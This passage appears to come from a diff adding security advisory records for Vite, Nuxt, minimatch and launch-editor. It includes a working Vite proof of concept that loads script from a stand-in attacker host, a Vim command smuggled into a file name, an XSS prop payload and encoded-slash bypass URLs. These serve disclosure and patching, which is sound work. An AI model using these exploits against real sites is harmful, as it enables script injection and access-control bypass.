as both the transform `path` and the input to `path.join`. The value passed to `path.join` still includes its query text.\n\nChromium preserves `/../../package.json` because it follows `?` and is therefore query text. Vite treats the same characters as filesystem path components, so the `..` components resolve the derived filename to the existing project `package.json`.\n\n[The existing file branch in `indexHtml.ts`](https://github.com/vitejs/vite/blob/421615865dad3ed39137d17281814fc78a41246c/packages/vite/src/node/server/middlewares/indexHtml.ts#L216-L232) checks that filename with `fs.existsSync`, then preserves the `htmlPath` supplied by the attacker as `proxyModuleUrl`. [The inline module rewrite in the same file](https://github.com/vitejs/vite/blob/421615865dad3ed39137d17281814fc78a41246c/packages/vite/src/node/server/middlewares/indexHtml.ts#L271-L278) writes that value into the generated `src`:\n\n```html\n<script type=\"module\" src=\"//evil.example/payload.js?/../../package.json?html-proxy&index=0.js\"></script>\n```\n\nThe generated value is a valid URL. Its leading `//` tells the browser to request the module from `evil.example` using the Vite page's scheme. The attacker returns JavaScript for that request, and Chromium executes it in the Vite page.\n\n### PoC\n\n```js\nimport { createServer as createHttpServer } from 'node:http'\nimport { createRequire } from 'node:module'\nimport { dirname, join } from 'node:path'\nimport { fileURLToPath, pathToFileURL } from 'node:url'\n\nconst directory = dirname(fileURLToPath(import.meta.url))\nconst require = createRequire(join(directory, 'package.json'))\nconst { chromium } = require('playwright-chromium')\nconst viteModule = await import(\n  pathToFileURL(require.resolve('vite')).href\n)\nconst createViteServer =\n  viteModule.createServer ?? viteModule.default.createServer\n\n// This loopback server stands in for a separately hosted attacker website.\nconst attackerPort = 4173\nconst exploitPath = `//127.0.0.1:${attackerPort}/payload.js?/../../package.json`\nconst html = '<script type=\"module\">document.body.textContent = \"Vite app\"</script>'\n\nconst listen = (server, port = 0) =>\n  new Promise((resolve, reject) => {\n    server.once('error', reject)\n    server.listen(port, '127.0.0.1', () => {\n      server.off('error', reject)\n      resolve(server.address().port)\n    })\n  })\n\nconst close = (server) =>\n  new Promise((resolve, reject) => {\n    server.close((error) => (error ? reject(error) : resolve()))\n  })\n\nlet attackerRequest = null\nconst attacker = createHttpServer((request, response) => {\n  attackerRequest = request.url\n  response.writeHead(200, {\n    'access-control-allow-origin': '*',\n    'content-type': 'text/javascript',\n  })\n  response.end(\n    \"document.documentElement.dataset.viteXssPoc = 'executed'\",\n  )\n})\n\nconst vite = await createViteServer({\n  appType: 'custom',\n  configFile: false,\n  root: directory,\n  server: {\n    hmr: false,\n    middlewareMode: true,\n    watch: null,\n  },\n})\n\nconst application = createHttpServer((request, response) => {\n  vite.middlewares(request, response, async (error) => {\n    if (error) {\n      response.destroy(error)\n      return\n    }\n\n    try {\n      const transformed = await vite.transformIndexHtml(request.url, html)\n      response.writeHead(200, { 'content-type': 'text/html' })\n      response.end(transformed)\n    } catch (transformError) {\n      response.destroy(transformError)\n    }\n  })\n})\n\nawait listen(attacker, attackerPort)\nconst applicationPort = await listen(application)\nconst browser = await chromium.launch({ headless: true })\n\ntry {\n  const page = await browser.newPage()\n  await page.goto(`http://127.0.0.1:${applicationPort}${exploitPath}`)\n  await page.waitForFunction(\n    () => document.documentElement.dataset.viteXssPoc === 'executed',\n  )\n\n  console.log(`attacker request: ${attackerRequest}`)\n  console.log('JavaScript from the attacker server executed in the Vite page')\n} finally {\n  await browser.close()\n  await close(application)\n  await vite.close()\n  await close(attacker)\n}\n```\n\nObserved output on Vite 8.2.1:\n```text\nattacker request: /payload.js?/../../package.json?html-proxy&index=0.js\nJavaScript from the attacker server executed in the Vite page\n```",
+      "id": "GHSA-9jrq-w75r-8gcw",
+      "modified": "2026-10-21T17:00:26.569382874Z",
+      "published": "2026-10-21T16:48:14Z",
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/vitejs/vite/security/advisories/GHSA-9jrq-w75r-8gcw"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-112945"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/vitejs/vite/pull/23653"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/vitejs/vite/commit/7dafd8e56f152403a3230608fa4005273c2e9e17"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/vitejs/vite"
+        }
+      ],
+      "schema_version": "1.9.0",
+      "severity": [
+        {
+          "score": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:A/VC:L/VI:L/VA:N/SC:N/SI:N/SA:N",
+          "type": "CVSS_V4"
+        }
+      ],
+      "summary": "Vite: Cross origin script execution through Vite custom middleware"
+    },
+    {
+      "affected": [
+        {
+          "database_specific": {
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-f3x9-2chm-73c8/GHSA-f3x9-2chm-73c8.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "nuxt",
+            "purl": "pkg:npm/nuxt"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "4.0.0"
+                },
+                {
+                  "fixed": "4.6.4"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "< 4.0.0",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-f3x9-2chm-73c8/GHSA-f3x9-2chm-73c8.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "nuxt",
+            "purl": "pkg:npm/nuxt"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "3.0.0"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-f3x9-2chm-73c8/GHSA-f3x9-2chm-73c8.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "@nuxt/nitro-server",
+            "purl": "pkg:npm/%40nuxt/nitro-server"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "4.2.0"
+                },
+                {
+                  "fixed": "4.6.4"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "< 4.0.0",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-f3x9-2chm-73c8/GHSA-f3x9-2chm-73c8.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "@nuxt/nitro-server",
+            "purl": "pkg:npm/%40nuxt/nitro-server"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "3.20.0"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-f3x9-2chm-73c8/GHSA-f3x9-2chm-73c8.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "@nuxt/vite-server",
+            "purl": "pkg:npm/%40nuxt/vite-server"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "4.6.0"
+                },
+                {
+                  "fixed": "4.6.4"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        }
+      ],
+      "aliases": ["CVE-2026-128071"],
+      "database_specific": {
+        "cwe_ids": ["CWE-436", "CWE-863"],
+        "github_reviewed": true,
+        "github_reviewed_at": "2026-11-16T14:59:45Z",
+        "nvd_published_at": "2026-11-13T18:17:35Z",
+        "severity": "MODERATE"
+      },
+      "details": "### Summary\n\nNuxt matches route rules against the request path with encoded slashes (`%2F`) left encoded, while the page router decodes them into route params. A request that spells a slash as `%2F` can therefore render a page through a catch-all route without the route rules configured for the path it resolves to. The fix for [GHSA-6gq8-jgmh-3ffp](https://github.com/nuxt/nuxt/security/advisories/GHSA-6gq8-jgmh-3ffp) deliberately left reserved escapes such as `%2F` encoded, so it did not cover this form.\n\n### Impact\n\nAn unauthenticated attacker can bypass route rules that protect paths served by a catch-all page route, or by a custom route whose param can span several segments.\n\n```ts\nexport default defineNuxtConfig({\n  routeRules: {\n    '/docs/internal/**': { appMiddleware: 'auth', headers: { 'X-Frame-Options': 'DENY' } },\n    '/admin/**': { redirect: '/login' },\n  },\n})\n```\n\nWith `app/pages/docs/[...slug].vue`, `/docs/internal/guide` runs `auth`, but `/docs/internal%2Fguide` renders the same page without running `auth` and without the header. With a root `app/pages/[...slug].vue`, `/admin%2Fsecret` is rendered instead of redirected.\n\nThe rules skipped include server-side `redirect`, `headers`, `proxy`, `ssr` and `noScripts`, and `appMiddleware`, `appLayout` and `redirect` as matched in the app during server rendering and client navigation. `getRouteRules` returns the same incomplete result.\n\nWhether the page then shows protected content depends on how it reads the route:\n\n- With a route such as `definePageMeta({ path: '/docs/:path(.*)' })`, `route.params.path` is `internal/guide` for both requests.\n- With a repeatable catch-all (`[...slug].vue`), `route.params.slug` is `['internal/guide']` instead of `['internal', 'guide']`, so a page that joins the segments (`slug.join('/')`) to load content loads the protected resource.\n- `route.path` keeps the encoding (`/docs/internal%2Fguide`), so a page that loads content by `route.path` does not resolve it.\n\nNot affected:\n\n- Static page routes and params that match a single segment. `/docs%2Finternal` does not match `app/pages/docs/internal.vue`.\n- API handlers in `server/api` and `server/routes`. As far as we can tell, Nitro matches these against the same path as its route rules, so a handler and the rules for it agree.\n\nBrowsers send `%2F` in a path as written, so a plain link is enough to reach the page.\n\n### Patches\n\nFixed in `nuxt@4.6.4`, together with `@nuxt/nitro-server@4.6.4` and `@nuxt/vite-server@4.6.4`, which it depends on. Route rules are now resolved for both the request path and the path with each `%2F` read as a separator, and the rules matched by either apply. Nuxt 3 has reached end of life and will not receive a fix.\n\n### Workarounds\n\nReject page requests whose path contains an encoded slash in a server middleware:\n\n```ts\n// server/middleware/encoded-slash.ts\nexport default defineEventHandler((event) => {\n  if (/%2f/i.test(event.path.split('?')[0])) {\n    throw createError({ statusCode: 404 })\n  }\n})\n```\n\nThis also rejects legitimate uses, such as an API route that takes a scoped package name (`@scope%2Fname`) as a param; narrow the check to the path prefixes your route rules protect if you need those.\n\nA reverse proxy or CDN that rejects or decodes encoded slashes before forwarding the request also removes the mismatch.\n\n### Credits\n\nThanks to Riahi Foudhil for reporting this issue.",
+      "id": "GHSA-f3x9-2chm-73c8",
+      "modified": "2026-11-16T15:15:04.039396542Z",
+      "published": "2026-11-16T14:59:45Z",
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/nuxt/nuxt/security/advisories/GHSA-f3x9-2chm-73c8"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-128071"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/nuxt/nuxt/commit/084396b101e3b4d3545e86ff80dc313496bc87c0"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/nuxt/nuxt"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/nuxt/nuxt/releases/tag/v4.6.4"
+        }
+      ],
+      "schema_version": "1.9.2",
+      "severity": [
+        {
+          "score": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:N",
+          "type": "CVSS_V3"
+        }
+      ],
+      "summary": "Nuxt: Incomplete fix for GHSA-6gq8-jgmh-3ffp: an encoded slash (`%2F`) in the request path bypasses route rules on catch-all page routes"
+    },
+    {
+      "affected": [
+        {
+          "database_specific": {
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-g3hv-75wg-m249/GHSA-g3hv-75wg-m249.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "minimatch",
+            "purl": "pkg:npm/minimatch"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "7.0.0"
+                },
+                {
+                  "fixed": "11.0.1"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        }
+      ],
+      "aliases": ["CVE-2026-118764"],
+      "database_specific": {
+        "cwe_ids": ["CWE-405"],
+        "github_reviewed": true,
+        "github_reviewed_at": "2026-10-30T23:09:55Z",
+        "nvd_published_at": "2026-10-29T17:18:07Z",
+        "severity": "MODERATE"
+      },
+      "details": "minimatch 10.2.6 contains an attacker-controlled pattern amplification in firstPhasePreProcess() when optimizationLevel >= 2.\n\nresearcher: Reid Downing (b1nv0id)\nfiles: \n\n- src/index.ts: 690-770\n- src/index.ts: 780-796\n\nissue:\ninput-controlled growth of globParts during first-phase preprocessing, followed by quadratic second-phase processing.\n\nthe **/../ transformation clones a globparts entry and appends the clone to the same globparts array:\n```\nparts.splice(gs, 1)\nconst other = parts.slice(0)\nother[gs] = '**'\nglobParts.push(other)\n```\nthis occurs inside a do...while (didSomething) fixpoint loop, allowing generated entries to be processed again.\n\nthe expanded globparts array is subsequently processed by secondPhasePreProcess(), which performs pairwise comparisons:\n```\nfor (let i = 0; i < globParts.length - 1; i++) {\n  for (let j = i + 1; j < globParts.length; j++) {\n    this.partsMatch(...)\n  }\n}\n```\nan attacker who can supply a glob pattern can therefore cause additional pattern entries to be generated during preprocessing, followed by quadratic pairwise processing, resulting in excessive cpu and memory consumption.",
+      "id": "GHSA-g3hv-75wg-m249",
+      "modified": "2026-11-04T17:01:25.850114200Z",
+      "published": "2026-10-30T23:09:55Z",
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/isaacs/minimatch/security/advisories/GHSA-g3hv-75wg-m249"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-118764"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/isaacs/minimatch/commit/297b6c1a01f2410b3ba1ebed14ba222d0c3c1033"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/isaacs/minimatch/commit/77a0f5c4b80bdc641c3c930a1d9edf5ad2db57f8"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/isaacs/minimatch/commit/fd0b3ab9cbc5bf1aff1c99f1f46e413c2b3340da"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/isaacs/minimatch"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/isaacs/minimatch/releases/tag/v11.0.1"
+        }
+      ],
+      "schema_version": "1.9.2",
+      "severity": [
+        {
+          "score": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:L/SC:N/SI:N/SA:N",
+          "type": "CVSS_V4"
+        }
+      ],
+      "summary": "minimatch has potential denial of service via globparts amplification"
+    },
+    {
+      "affected": [
+        {
+          "database_specific": {
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-hf59-9xwc-2g4p/GHSA-hf59-9xwc-2g4p.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "nuxt",
+            "purl": "pkg:npm/nuxt"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "4.4.6"
+                },
+                {
+                  "fixed": "4.6.4"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "< 4.0.0",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-hf59-9xwc-2g4p/GHSA-hf59-9xwc-2g4p.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "nuxt",
+            "purl": "pkg:npm/nuxt"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "3.21.6"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-hf59-9xwc-2g4p/GHSA-hf59-9xwc-2g4p.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "@nuxt/nitro-server",
+            "purl": "pkg:npm/%40nuxt/nitro-server"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "4.4.6"
+                },
+                {
+                  "fixed": "4.6.4"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "< 4.0.0",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-hf59-9xwc-2g4p/GHSA-hf59-9xwc-2g4p.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "@nuxt/nitro-server",
+            "purl": "pkg:npm/%40nuxt/nitro-server"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "3.21.6"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        }
+      ],
+      "aliases": ["CVE-2026-128076"],
+      "database_specific": {
+        "cwe_ids": ["CWE-116", "CWE-349"],
+        "github_reviewed": true,
+        "github_reviewed_at": "2026-11-16T15:02:22Z",
+        "nvd_published_at": "2026-11-13T18:17:37Z",
+        "severity": "LOW"
+      },
+      "details": "### Summary\n\nThe fix for CVE-2026-46342 (GHSA-g8wj-3cr3-6w7v) binds each `/__nuxt_island/<Name>_<hash>.json` path to its props by hashing the `(name, props, context, source)` tuple. That hash was computed over `ohash`'s serialization, which does not escape quotes inside strings or delimiters inside keys, so two different prop objects can produce the same hash. A request with crafted props can therefore pass validation for another island's path and render different content at that path.\n\n### Impact\n\nFor example, these two prop objects serialize identically and share one island path:\n\n```js\n{ html: '', note: '<img src=x onerror=\"alert(1)\">' }\n{ html: '\\',note:\\'<img src=x onerror=\"alert(1)\">' }\n```\n\nThis reopens the scenarios described in GHSA-g8wj-3cr3-6w7v:\n\n- **`nuxt generate` / prerendering.** Nuxt caches prerendered island responses by path. If the crawler reaches a link to the colliding URL (for example in user-submitted content included in the build) before it renders the page that uses the legitimate props, the colliding response is written into the generated page.\n- **Path-keyed shared caches.** A CDN or reverse proxy that caches `/__nuxt_island/*` by path only, ignoring the query, can be primed with the colliding response.\n\nAn attacker has to construct props that collide with a specific legitimate tuple, which in practice means at least part of that tuple is a string they control (for example a stored comment or profile field passed as a prop). Where a prop reaches an unsafe HTML sink in the island (`v-html`, `innerHTML`, a renderer treating a prop as HTML), the substituted response can execute script in the site's origin. Without such a sink, the impact is content substitution.\n\nApplications are not affected if they do not use server components or `<NuxtIsland>`, or if no island receives attacker-influenced string props. Server-rendered responses that are not cached by path alone are also unaffected.\n\n### Patches\n\nFixed in `nuxt@4.6.4` and `@nuxt/nitro-server@4.6.4`. The island hash is now computed over a canonical JSON encoding of the tuple, in which strings and keys are escaped, so different props can no longer produce the same hash.\n\nIsland hashes change as a result. Clients that build island URLs themselves should use the exported `getIslandHash` rather than hashing with `ohash` directly.\n\nNuxt 3 has reached end of life and will not receive a fix. Upgrade to Nuxt 4.\n\n### Workarounds\n\n- Ensure any intermediary cache keys `/__nuxt_island/*` on the full query string, not on the path alone.\n- Treat island props as untrusted input and do not pass them to `v-html` or other HTML sinks without sanitisation.\n- When prerendering, avoid including user-submitted links to `/__nuxt_island/` in crawled pages, for example by excluding that prefix with `nitro.prerender.ignore`:\n\n```ts\nexport default defineNuxtConfig({\n  nitro: {\n    prerender: {\n      ignore: [route => route.startsWith('/__nuxt_island/') && route.includes('?')],\n    },\n  },\n})\n```\n\n### Credits\n\nThanks to rat5ak for reporting this issue.",
+      "id": "GHSA-hf59-9xwc-2g4p",
+      "modified": "2026-11-16T15:15:04.090176607Z",
+      "published": "2026-11-16T15:02:22Z",
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/nuxt/nuxt/security/advisories/GHSA-hf59-9xwc-2g4p"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-128076"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/nuxt/nuxt/commit/6f1b93c643355688bc9e2d7434723f7fd3f25092"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/nuxt/nuxt"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/nuxt/nuxt/releases/tag/v4.6.4"
+        }
+      ],
+      "schema_version": "1.9.2",
+      "severity": [
+        {
+          "score": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:N/I:L/A:N",
+          "type": "CVSS_V3"
+        }
+      ],
+      "summary": "Nuxt: Colliding island props can share one `/__nuxt_island` path (incomplete fix for CVE-2026-46342)"
+    },
+    {
+      "affected": [
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 2.14.1",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-r825-w8mm-5pxw/GHSA-r825-w8mm-5pxw.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "launch-editor",
+            "purl": "pkg:npm/launch-editor"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "2.14.2"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 8.3.2",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-r825-w8mm-5pxw/GHSA-r825-w8mm-5pxw.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "8.3.0"
+                },
+                {
+                  "fixed": "8.3.3"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 8.2.3",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-r825-w8mm-5pxw/GHSA-r825-w8mm-5pxw.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "8.2.0"
+                },
+                {
+                  "fixed": "8.2.4"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 8.1.5",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-r825-w8mm-5pxw/GHSA-r825-w8mm-5pxw.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "8.0.0"
+                },
+                {
+                  "fixed": "8.1.6"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 7.3.6",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-r825-w8mm-5pxw/GHSA-r825-w8mm-5pxw.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "7.0.0"
+                },
+                {
+                  "fixed": "7.3.7"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 6.4.3",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-r825-w8mm-5pxw/GHSA-r825-w8mm-5pxw.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "6.4.4"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 1.0.0",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-r825-w8mm-5pxw/GHSA-r825-w8mm-5pxw.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite-plus",
+            "purl": "pkg:npm/vite-plus"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "1.1.0"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        }
+      ],
+      "aliases": ["CVE-2026-112944"],
+      "database_specific": {
+        "cwe_ids": ["CWE-88"],
+        "github_reviewed": true,
+        "github_reviewed_at": "2026-10-20T19:51:52Z",
+        "nvd_published_at": "2026-10-20T15:17:17Z",
+        "severity": "MODERATE"
+      },
+      "details": "### Summary\n\n`launch-editor` forwarded file paths directly to editors without sanitization. If a path resembles a CLI flag, editors like Vim may interpret it as a command, potentially causing unintended file overwrites or command execution.\n\n### Impact\n\n#### Direct `launch-editor` users\n\nOnly apps that match all of the following conditions are affected:\n\n- The attacker is able to create a file system entry (e.g. a file or directory) starting with `+` or `-` in the working directory\n- The user uses or the app specifies any of the following editors:\n  - Vim (including gVim)\n  - MacVim\n  - Emacs (including Emacsclient)\n  - Notepad++ (only if using a plugin exposing dangerous operations via plugin messages)\n- The first argument of `launchEditor` can start with `+` or `-` or the user is using WSL\n\n#### `launch-editor-middleware` users\n\nOnly apps that match the following conditions are affected:\n\n- The attacker is able to create a file system entry (e.g. a file or directory) starting with `+` or `-` in the working directory\n- The user uses or the app specifies any of the following editors:\n  - Vim (including gVim)\n  - MacVim\n  - Emacs (including Emacsclient)\n  - Notepad++ (only if using a plugin exposing dangerous operations via plugin messages)\n- launch-editor older than v2.2.0 is used, or the user is using WSL\n\n#### Vite users\n\nOnly apps that match the following conditions are affected:\n\n- The attacker is able to create a file system entry (e.g. a file or directory) starting with `+` or `-` in the working directory\n- The user uses or the app specifies any of the following editors:\n  - Vim (including gVim)\n  - MacVim\n  - Emacs (including Emacsclient)\n  - Notepad++ (only if using a plugin exposing dangerous operations via plugin messages)\n- The user is using WSL\n\n### Details\n\n`launchEditor(file)` function passes the file name as-is to the editor if the file with that file name exists. If the file name starts with `-` (also `+` for Vim), the editor treats them as flags rather than positional arguments. For example, Vim treats arguments starting with `+` as an Ex command. As a result, an existing relative directory such as:\n```\n+call writefile([\"SAFE_MARKER\"],\"LAUNCH_EDITOR_MARKER\")|qa!\n```\nis not treated as a filename when passed to Vim. Vim executes the embedded Ex command.\n\nThe following editor has a potentially destructive operation exposed to the CLI arguments:\n- Vim (including gVim)\n- MacVim\n- Emacs (including Emacsclient)\n- Notepad++ (only if using a plugin exposing dangerous operations via plugin messages)\n\n`launch-editor-middleware` v2.2.0+ converts the passed file path to an absolute path so those are not affected as long as the user is not using WSL. For WSL, `launch-editor` converts the paths to relative paths internally, so those are still affected.\n\nVite 2.0.0+ uses `launch-editor-middleware` v2.2.0+ so the WSL users are only affected.",
+      "id": "GHSA-r825-w8mm-5pxw",
+      "modified": "2026-10-20T20:00:04.608907013Z",
+      "published": "2026-10-20T19:51:52Z",
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/vitejs/launch-editor/security/advisories/GHSA-r825-w8mm-5pxw"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-112944"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/vitejs/launch-editor/pull/156"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/vitejs/launch-editor/commit/f6e6701bb1f16f2dd242b321374f1b6cca6eb6d4"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/vitejs/launch-editor"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/vitejs/launch-editor/releases/tag/v2.14.2"
+        }
+      ],
+      "schema_version": "1.9.0",
+      "severity": [
+        {
+          "score": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:L/VI:L/VA:L/SC:N/SI:N/SA:N",
+          "type": "CVSS_V4"
+        }
+      ],
+      "summary": "launch-editor: Editor CLI flag misinterpretation causing arbitrary command execution for some editors"
+    },
+    {
+      "affected": [
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 8.3.2",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-rq7h-c2jc-7f22/GHSA-rq7h-c2jc-7f22.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "8.3.0"
+                },
+                {
+                  "fixed": "8.3.3"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 8.2.3",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-rq7h-c2jc-7f22/GHSA-rq7h-c2jc-7f22.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "8.2.0"
+                },
+                {
+                  "fixed": "8.2.4"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 8.1.5",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-rq7h-c2jc-7f22/GHSA-rq7h-c2jc-7f22.json"
+          },
+          "package": {
+            "ecosystem": "npm",
+            "name": "vite",
+            "purl": "pkg:npm/vite"
+          },
+          "ranges": [
+            {
+              "events": [
+                {
+                  "introduced": "8.0.0"
+                },
+                {
+                  "fixed": "8.1.6"
+                }
+              ],
+              "type": "SEMVER"
+            }
+          ]
+        },
+        {
+          "database_specific": {
+            "last_known_affected_version_range": "<= 7.3.6",
+            "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-rq7h-c2jc-7f22/GHSA-rq7h-c2jc-7f22.json"
+          },
